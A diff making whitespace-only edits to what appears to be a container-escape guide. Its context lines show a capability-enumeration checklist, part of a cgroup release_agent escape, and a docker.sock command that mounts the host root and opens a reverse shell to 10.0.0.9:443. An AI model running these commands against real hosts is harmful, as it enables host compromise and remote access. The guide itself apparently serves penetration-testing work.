@@ -12,6 +12,7 @@ shared kernel becomes a direct path to the host.
 ## Triage: what makes a container escapable
 
 Run `scripts/escape_enum.sh` inside the target. Key signals:
+
 - `--privileged` (all caps + unmasked `/sys`, `/proc`, devices) — `capsh --print`, `cat /proc/1/status | grep Cap`
 - Dangerous caps: `CAP_SYS_ADMIN`, `CAP_SYS_PTRACE`, `CAP_SYS_MODULE`, `CAP_DAC_READ_SEARCH`, `CAP_DAC_OVERRIDE`
 - `hostPID: true` / shared PID ns — `ls -la /proc/1/exe` shows host init
@@ -43,6 +44,7 @@ chmod +x /cmd
 sh -c "echo \$\$ > /tmp/cgrp/x/cgroup.procs"              # join+exit empty cgroup -> fires release_agent
 sleep 1; cat /output
 ```
+
 Note: cgroup-v1 only. Pure-cgroup-v2 hosts have no `release_agent` — use `core_pattern` or the runtime
 CVEs instead. CVE-2022-0492 is the unprivileged variant (write `release_agent` without CAP_SYS_ADMIN
 when running with no `cgroup` namespace and an unconfined profile) — historically important; most
@@ -100,7 +102,7 @@ docker -H unix:///var/run/docker.sock run -v /:/host --privileged --rm alpine \
   chroot /host sh -c 'id; bash -i >& /dev/tcp/10.0.0.9/443 0>&1'
 ```
 For containerd/CRI-O use `crictl`/`ctr` against the socket: `ctr -a /run/containerd/containerd.sock
-images pull docker.io/library/alpine:latest && ctr run --privileged --mount type=bind,src=/,dst=/host,options=rbind:rw ... `.
+images pull docker.io/library/alpine:latest && ctr run --privileged --mount type=bind,src=/,dst=/host,options=rbind:rw ...`.
 
 ## 5. `hostPath` `/` mount → write the host filesystem
 
